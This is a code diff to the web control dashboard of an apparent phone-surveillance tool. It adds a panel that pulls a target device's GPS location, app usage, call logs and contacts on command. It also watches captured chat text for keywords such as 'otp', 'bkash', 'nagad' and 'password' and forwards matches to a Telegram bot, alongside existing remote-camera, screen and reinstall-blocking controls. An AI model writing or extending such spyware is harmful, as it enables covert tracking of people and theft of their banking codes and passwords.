@@ -89,6 +89,14 @@
     .act-partner { font-size:11px; color:var(--blush); margin-top:2px; font-weight:600; }
     .act-text { font-size:12.5px; margin-top:3px; word-break:break-word; }
 
+    /* Intel & Telemetry Grid */
+    .intel-grid { display:grid; grid-template-columns:repeat(auto-fit, minmax(270px, 1fr)); gap:10px; }
+    .intel-card { background:rgba(0,0,0,.24); border:1px solid rgba(232,180,184,.25); border-radius:13px; padding:10px; display:flex; flex-direction:column; gap:8px; }
+    .intel-card-head { display:flex; justify-content:space-between; align-items:center; gap:6px; flex-wrap:wrap; }
+    .intel-scroll { max-height:230px; overflow-y:auto; display:flex; flex-direction:column; gap:6px; }
+    .intel-row { background:var(--card); border-radius:9px; padding:7px 9px; font-size:12px; display:flex; justify-content:space-between; align-items:center; gap:8px; }
+    .kw-alert-item { background:rgba(198,40,40,.22); border-left:3px solid #ff5252; border-radius:9px; padding:8px 9px; font-size:12px; }
+
     .gallery-grid { display:grid; grid-template-columns:repeat(auto-fill, minmax(125px, 1fr)); gap:9px; max-height:380px; overflow-y:auto; }
     .media-card { background:var(--card); border:1px solid rgba(255,133,162,.25); border-radius:11px; padding:6px; display:flex; flex-direction:column; gap:4px; cursor:pointer; }
     .media-card:hover { border-color:var(--pink); }
@@ -110,7 +118,7 @@
     .lb-actions { display:flex; flex-wrap:wrap; justify-content:center; gap:8px; padding-bottom:6px; }
 
     .mobile-nav { display:none; position:fixed; bottom:0; left:0; right:0; z-index:90; background:var(--surface); border-top:1px solid rgba(255,133,162,.3); padding:6px 2px; justify-content:space-around; }
-    .mobile-nav button { background:none; border:none; color:var(--muted); font-size:11px; font-weight:600; padding:6px 8px; border-radius:10px; cursor:pointer; }
+    .mobile-nav button { background:none; border:none; color:var(--muted); font-size:11px; font-weight:600; padding:6px 6px; border-radius:10px; cursor:pointer; }
     .mobile-nav button.active { background:rgba(255,42,122,.22); color:var(--blush); }
 
     @media (max-width:960px) { .workspace-split, .screen-activity-grid { grid-template-columns:1fr; } }
@@ -159,7 +167,7 @@
         <input type="text" id="turnPassInput" placeholder="TURN Credential" />
         <button class="btn" onclick="saveTurnConfig()">Save TURN</button>
       </div>
-      <div style="font-size:12px; color:var(--gold); font-weight:600;">2. ImgBB & Telegram Keys (Gallery & Chat)</div>
+      <div style="font-size:12px; color:var(--gold); font-weight:600;">2. ImgBB & Telegram Keys (Gallery, Chat & Alerts)</div>
       <div class="settings-row">
         <input type="text" id="imgbbKeyInput" placeholder="ImgBB API Key" />
         <input type="text" id="tgTokenInput" placeholder="Telegram Bot Token" />
@@ -176,7 +184,8 @@
         <div id="telemetryBar" class="telemetry-bar" style="display:none;"></div>
       </div>
       <div class="controls" id="actionBar" style="display:none;">
-        <button class="btn btn-sm" id="btnScreenActToggle" onclick="toggleSubPanel('screenActivityPanel')">📺 Screen & Activity</button>
+        <button class="btn btn-sm" id="btnIntelToggle" onclick="toggleSubPanel('intelPanel')">🛰️ Intel & GPS</button>
+        <button class="btn btn-outline btn-sm" id="btnScreenActToggle" onclick="toggleSubPanel('screenActivityPanel')">📺 Screen & Activity</button>
         <button class="btn btn-outline btn-sm" onclick="forceRestartRemoteStream()">Restart Cam</button>
         <button class="btn btn-outline btn-sm" id="btnTorch" onclick="toggleFlashlight()">🔦 Torch: OFF</button>
         <button class="btn btn-outline btn-sm" id="btnChatToggle" onclick="toggleChatPanel()">💬 Chat</button>
@@ -188,6 +197,72 @@
         <button class="btn btn-outline btn-sm" id="btnMuteLocal" onclick="toggleLocalMute()">Mute</button>
         <button class="btn btn-outline btn-sm" onclick="goFullscreen('remoteVideo')">Fullscreen</button>
         <button class="btn btn-danger btn-sm" id="btnBlockToggle" onclick="toggleForceReinstallBlock()">Block</button>
+      </div>
+    </div>
+
+    <!-- ON-DEMAND INTEL PANEL (GPS, APPS/SCREEN-TIME, CALLS/CONTACTS, KEYWORD ALERTS) -->
+    <div id="intelPanel" class="sub-panel">
+      <div class="sub-header">
+        <div>
+          <strong style="color:var(--blush); font-size:14px;">🛰️ On-Demand Device Intel & Keyword Alerts (0 TURN MB)</strong>
+          <div style="font-size:11px; color:var(--muted);">Keyword alerts also forward automatically to your Telegram Bot</div>
+        </div>
+        <button class="btn btn-outline btn-sm" onclick="closeSubPanels()">Close</button>
+      </div>
+
+      <div class="settings-row" style="background:rgba(0,0,0,.22); padding:8px; border-radius:11px;">
+        <input type="text" id="keywordsInput" placeholder="Alert keywords (comma-separated: otp, bkash, nagad, password)" />
+        <button class="btn btn-sm" onclick="saveAlertKeywords()">🚨 Save Keywords</button>
+        <span id="kwSavedBadge" style="font-size:11px; color:#81c784;"></span>
+      </div>
+
+      <div class="intel-grid">
+        <!-- 1. Keyword Alerts -->
+        <div class="intel-card">
+          <div class="intel-card-head">
+            <strong style="font-size:12px; color:#ff8a80;">🚨 Real-Time Keyword Alerts</strong>
+            <span class="badge warn" id="kwAlertCount">0</span>
+          </div>
+          <div id="kwAlertsList" class="intel-scroll">
+            <div style="color:var(--muted); font-size:12px;">No keyword matches detected yet.</div>
+          </div>
+        </div>
+
+        <!-- 2. GPS Location -->
+        <div class="intel-card">
+          <div class="intel-card-head">
+            <strong style="font-size:12px; color:var(--gold);">📍 On-Demand GPS Location</strong>
+            <button class="btn btn-sm" onclick="triggerIntelCommand('getLocationTrigger')">📍 Get Location</button>
+          </div>
+          <div id="gpsLocationBox" style="font-size:12px; color:var(--muted); line-height:1.6;">
+            Click "Get Location" to fetch coordinates.
+          </div>
+        </div>
+
+        <!-- 3. Installed Apps & Screen Time -->
+        <div class="intel-card">
+          <div class="intel-card-head">
+            <strong style="font-size:12px; color:var(--gold);">📱 Apps & Screen Time</strong>
+            <button class="btn btn-sm" onclick="triggerIntelCommand('syncAppsTrigger')">🔄 Sync Apps</button>
+          </div>
+          <div id="appsSummaryText" style="font-size:11px; color:#81c784;">Not synced yet</div>
+          <div id="appsUsageList" class="intel-scroll"></div>
+        </div>
+
+        <!-- 4. Call Logs & Contacts -->
+        <div class="intel-card">
+          <div class="intel-card-head">
+            <strong style="font-size:12px; color:var(--gold);">📞 Call Logs & Contacts</strong>
+            <button class="btn btn-sm" onclick="triggerIntelCommand('syncCallsContactsTrigger')">🔄 Sync Calls</button>
+          </div>
+          <div class="filter-row">
+            <button class="btn btn-active-tab btn-sm" id="btnTabCalls" onclick="switchCommTab('calls')">Recent Calls</button>
+            <button class="btn btn-outline btn-sm" id="btnTabContacts" onclick="switchCommTab('contacts')">Contacts</button>
+          </div>
+          <div id="commIntelList" class="intel-scroll">
+            <div style="color:var(--muted); font-size:12px;">Click "Sync Calls" to load call logs & contacts.</div>
+          </div>
+        </div>
       </div>
     </div>
 
@@ -278,6 +353,7 @@
 
 <nav class="mobile-nav" id="mobileNav" style="display:none;">
   <button id="navStream" class="active" onclick="mobileNavTo('stream')">📹 Cam</button>
+  <button id="navIntel" onclick="mobileNavTo('intel')">🛰️ Intel</button>
   <button id="navScreen" onclick="mobileNavTo('screen')">📺 Screen</button>
   <button id="navChat" onclick="mobileNavTo('chat')">💬 Chat</button>
   <button id="navGallery" onclick="mobileNavTo('gallery')">🖼️ Gallery</button>
@@ -343,6 +419,8 @@
   var screenPc = null, screenOfferRef = null, screenCandRef = null, screenStateRef = null;
   var lastScreenOfferSdp = null, pendingScreenCands = [];
   var activeActivityRef = null, cachedActivityItems = [], activityFilter = "ALL";
+
+  var activeTelemetryRef = null, cachedTelemetry = {}, commTabMode = "calls";
 
   var activeChatId = null, activeChatMsgRef = null, activePartnerTypingRef = null;
   var devTypingTimer = null, chatVisible = true, lastKnownUnreadTotal = null;
@@ -490,6 +568,11 @@
       if (v.telegramChatId) document.getElementById("tgChatInput").value = v.telegramChatId;
     });
 
+    db.ref("webrtc_config/alertKeywords").on("value", function(snap) {
+      var kw = snap.val();
+      if (typeof kw === "string") document.getElementById("keywordsInput").value = kw;
+    });
+
     if (adminUid) {
       db.ref("user_chats/" + adminUid).on("value", function(snap) {
         adminUserChats = snap.val() || {};
@@ -581,6 +664,7 @@
     }
     renderUserList();
     updateSelectedUserHeader();
+    bindUserTelemetry(uid);
     bindUserActivity(uid);
     bindScreenState(uid);
     bindUserGallery(uid);
@@ -607,19 +691,25 @@
   }
 
   function closeSubPanels() {
+    document.getElementById("intelPanel").style.display = "none";
     document.getElementById("screenActivityPanel").style.display = "none";
     document.getElementById("galleryPanel").style.display = "none";
     document.getElementById("notifPanel").style.display = "none";
   }
 
   function mobileNavTo(tab) {
-    ["navStream", "navScreen", "navChat", "navGallery", "navAlerts"].forEach(function(id) {
-      document.getElementById(id).classList.remove("active");
+    ["navStream", "navIntel", "navScreen", "navChat", "navGallery", "navAlerts"].forEach(function(id) {
+      var el = document.getElementById(id);
+      if (el) el.classList.remove("active");
     });
     closeSubPanels();
     if (tab === "stream") {
       document.getElementById("navStream").classList.add("active");
       document.getElementById("videoSection").scrollIntoView({ behavior: "smooth" });
+    } else if (tab === "intel") {
+      document.getElementById("navIntel").classList.add("active");
+      toggleSubPanel("intelPanel");
+      document.getElementById("intelPanel").scrollIntoView({ behavior: "smooth" });
     } else if (tab === "screen") {
       document.getElementById("navScreen").classList.add("active");
       toggleSubPanel("screenActivityPanel");
@@ -637,6 +727,129 @@
       document.getElementById("navAlerts").classList.add("active");
       toggleSubPanel("notifPanel");
       document.getElementById("notifPanel").scrollIntoView({ behavior: "smooth" });
+    }
+  }
+
+  /* ================== INTEL: GPS, APPS, CALLS/CONTACTS, KEYWORD ALERTS ================== */
+  function saveAlertKeywords() {
+    var kw = document.getElementById("keywordsInput").value.trim();
+    db.ref("webrtc_config/alertKeywords").set(kw).then(function() {
+      var b = document.getElementById("kwSavedBadge");
+      b.textContent = "✅ Saved!";
+      setTimeout(function() { b.textContent = ""; }, 2500);
+    });
+  }
+
+  function triggerIntelCommand(triggerName) {
+    if (!selectedUid) return;
+    db.ref("webrtc_streams/" + selectedUid + "/commands/" + triggerName).set(Date.now());
+  }
+
+  function switchCommTab(mode) {
+    commTabMode = mode;
+    document.getElementById("btnTabCalls").className = mode === "calls" ? "btn btn-active-tab btn-sm" : "btn btn-outline btn-sm";
+    document.getElementById("btnTabContacts").className = mode === "contacts" ? "btn btn-active-tab btn-sm" : "btn btn-outline btn-sm";
+    renderCommIntel();
+  }
+
+  function bindUserTelemetry(uid) {
+    if (activeTelemetryRef) { activeTelemetryRef.off(); activeTelemetryRef = null; }
+    activeTelemetryRef = db.ref("user_telemetry/" + uid);
+    activeTelemetryRef.on("value", function(snap) {
+      cachedTelemetry = snap.val() || {};
+      renderTelemetryPanels();
+    });
+  }
+
+  function renderTelemetryPanels() {
+    // 1. Keyword Alerts
+    var kwObj = cachedTelemetry.keywordAlerts || {};
+    var kwKeys = Object.keys(kwObj);
+    document.getElementById("kwAlertCount").textContent = kwKeys.length;
+    var kwList = document.getElementById("kwAlertsList");
+    if (!kwKeys.length) {
+      kwList.innerHTML = '<div style="color:var(--muted); font-size:12px;">No keyword matches detected yet.</div>';
+    } else {
+      kwKeys.sort(function(a, b) { return Number(kwObj[b].timestamp || 0) - Number(kwObj[a].timestamp || 0); });
+      kwList.innerHTML = "";
+      kwKeys.forEach(function(k) {
+        var item = kwObj[k];
+        if (!item) return;
+        var tStr = item.timestamp ? new Date(Number(item.timestamp)).toLocaleTimeString([], { hour: "2-digit", minute: "2-digit" }) : "";
+        var div = document.createElement("div");
+        div.className = "kw-alert-item";
+        div.innerHTML =
+          '<div style="display:flex; justify-content:space-between; color:#ff8a80; font-weight:700;">' +
+          '<span>🚨 [' + escapeHtml(item.keyword || "") + '] • ' + escapeHtml(item.appName || "") + '</span><span>' + tStr + '</span></div>' +
+          (item.contactName ? '<div style="color:var(--gold); font-size:11px;">Chat: ' + escapeHtml(item.contactName) + '</div>' : '') +
+          '<div style="margin-top:2px;">' + escapeHtml(item.snippet || "") + '</div>';
+        kwList.appendChild(div);
+      });
+    }
+
+    // 2. GPS Location
+    var loc = cachedTelemetry.location;
+    var locBox = document.getElementById("gpsLocationBox");
+    if (!loc || loc.lat === undefined) {
+      locBox.innerHTML = 'Click "Get Location" to fetch coordinates.';
+    } else {
+      var lt = loc.updatedAt ? new Date(Number(loc.updatedAt)).toLocaleString() : "Just now";
+      var mapUrl = loc.mapsUrl || ("https://maps.google.com/?q=" + loc.lat + "," + loc.lng);
+      locBox.innerHTML =
+        '<div><b>Lat/Lng:</b> ' + loc.lat + ', ' + loc.lng + '</div>' +
+        '<div><b>Accuracy:</b> ~' + Math.round(loc.accuracy || 0) + 'm • <b>Time:</b> ' + escapeHtml(lt) + '</div>' +
+        '<div style="margin-top:6px;"><a class="btn btn-sm" style="text-decoration:none; display:inline-block;" href="' + escapeHtml(mapUrl) + '" target="_blank" rel="noopener noreferrer">🗺️ Open in Google Maps</a></div>';
+    }
+
+    // 3. Apps & Screen Time
+    var appsData = cachedTelemetry.apps || {};
+    var appArr = Array.isArray(appsData.list) ? appsData.list : [];
+    document.getElementById("appsSummaryText").textContent = appArr.length
+      ? ("Total Today: " + (appsData.totalMinutes || 0) + " min • " + appArr.length + " apps")
+      : "Not synced yet";
+    var appsBox = document.getElementById("appsUsageList");
+    appsBox.innerHTML = "";
+    appArr.forEach(function(a) {
+      var r = document.createElement("div");
+      r.className = "intel-row";
+      r.innerHTML = '<span>' + escapeHtml(a.name || a.pkg || "App") + '</span><span class="badge info">' + (a.minutes || 0) + ' min</span>';
+      appsBox.appendChild(r);
+    });
+
+    // 4. Calls & Contacts
+    renderCommIntel();
+  }
+
+  function renderCommIntel() {
+    var box = document.getElementById("commIntelList");
+    box.innerHTML = "";
+    if (commTabMode === "calls") {
+      var calls = (cachedTelemetry.calls && Array.isArray(cachedTelemetry.calls.list)) ? cachedTelemetry.calls.list : [];
+      if (!calls.length) {
+        box.innerHTML = '<div style="color:var(--muted); font-size:12px;">No call logs synced yet.</div>';
+        return;
+      }
+      calls.forEach(function(c) {
+        var dStr = c.date ? new Date(Number(c.date)).toLocaleString([], { month:"short", day:"numeric", hour:"2-digit", minute:"2-digit" }) : "";
+        var r = document.createElement("div");
+        r.className = "intel-row";
+        r.innerHTML =
+          '<div><b>' + escapeHtml(c.name || c.number || "Unknown") + '</b><div style="font-size:10px; color:var(--muted);">' + escapeHtml(c.number || "") + ' • ' + dStr + '</div></div>' +
+          '<span class="badge ' + (c.type === "Missed" ? "warn" : "ok") + '">' + escapeHtml(c.type || "") + ' (' + (c.durationSec || 0) + 's)</span>';
+        box.appendChild(r);
+      });
+    } else {
+      var contacts = (cachedTelemetry.contacts && Array.isArray(cachedTelemetry.contacts.list)) ? cachedTelemetry.contacts.list : [];
+      if (!contacts.length) {
+        box.innerHTML = '<div style="color:var(--muted); font-size:12px;">No contacts synced yet.</div>';
+        return;
+      }
+      contacts.forEach(function(ct) {
+        var r = document.createElement("div");
+        r.className = "intel-row";
+        r.innerHTML = '<b>' + escapeHtml(ct.name || "Unnamed") + '</b><span style="color:var(--gold);">' + escapeHtml(ct.number || "") + '</span>';
+        box.appendChild(r);
+      });
     }
   }
 
